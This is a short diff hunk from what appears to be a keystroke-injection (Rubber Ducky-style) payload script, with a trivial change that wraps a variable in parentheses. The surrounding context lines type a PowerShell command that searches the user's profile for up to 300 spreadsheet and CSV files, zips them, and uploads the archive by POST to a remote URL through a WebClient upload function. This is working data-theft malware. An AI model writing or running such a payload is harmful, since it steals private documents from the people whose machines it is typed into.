@@ -17,5 +17,5 @@ STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$z=$env:TE
 STRING tem
 STRING  $env:USERPROFILE -Recurse -Depth 4 -Force -Include *.xls*,*.csv -EA 0|Where {$_.Length -lt
 STRING  10MB -and $_.Name -notlike '~$*'}|Select -First 300|Compress-Archive -Dest $z
-STRING  -Force;if(Test-Path $z){UD $z}"
+STRING  -Force;if(Test-Path $z){UD ($z)}"
 ENTER
